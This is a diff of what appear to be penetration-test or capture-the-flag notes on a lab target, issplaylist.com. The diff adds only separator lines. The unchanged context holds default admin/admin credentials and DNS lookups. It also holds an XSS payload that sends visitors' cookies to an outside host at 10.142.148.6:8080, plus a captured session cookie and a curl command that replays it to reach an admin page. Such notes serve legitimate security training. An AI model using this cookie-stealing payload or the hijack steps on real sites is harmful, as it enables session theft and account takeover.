@@ -13,10 +13,16 @@ spacestation
 http://cam.issplaylist.com - admin/admin
 
 
+***
+
+
 IPs:
 issplaylist.com - 10.142.146.10
 
 ns1.sunsetisp.com - 10.142.147.5
+
+
+***
 
 
 DNS:
@@ -44,6 +50,9 @@ Camera
 dig +short @10.142.147.5 A cam.issplaylist.com
 10.142.145.170
 
+***
+
+
 Web Vulns:
 
 
@@ -58,6 +67,8 @@ Web Vulns:
 <script>alert(1);</script>
 
 
+***
+
 
 <script>document.location='http://10.142.148.6:8080/?'+document.cookie;</script>
 "wwwlogincookie": "0f186582606b62965d90e772e76a8a5620b11af9"
@@ -65,6 +76,8 @@ Web Vulns:
 document.cookie="wwwlogincookie=0f186582606b62965d90e772e76a8a5620b11af9"
 curl -b wwwlogincookie=0f186582606b62965d90e772e76a8a5620b11af9 "http://www.issplaylist.com/admin.html"
 
+
+***
 
 
 Webpage enumeration:
